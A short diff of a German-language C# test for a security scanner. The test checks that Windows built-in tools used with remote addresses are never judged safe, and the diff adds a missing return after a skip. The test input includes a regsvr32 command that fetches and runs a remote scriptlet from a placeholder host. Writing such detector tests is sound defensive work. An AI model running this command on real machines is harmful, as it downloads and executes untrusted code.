@@ -14,7 +14,7 @@ public class T0755_Gegenpruefung
     [Fact(DisplayName = "T-0755 Gegenprüfung HOCH: Windows-Werkzeuge und Interpreter mit Netz-Adresse, verdächtigem Ziel oder beliebigem Skript sind nie grün")]
     public void Lolbins_never_green()
     {
-        if (!OperatingSystem.IsWindows()) Ueberspringen.Weil("nur unter Windows prüfbar"); // T-0805: nicht still bestanden
+        if (!OperatingSystem.IsWindows()) { Ueberspringen.Weil("nur unter Windows prüfbar"); return; } // T-0805: nicht still bestanden
         var k32 = Path.Combine(Sys, "kernel32.dll");
         Finding A(string cmd, string? file = null) => SystemScan.Assess(Run(cmd, file), Ms);
         var regsvr = A(@"regsvr32 /s /n /u /i:http://example.invalid/x.sct scrobj.dll");
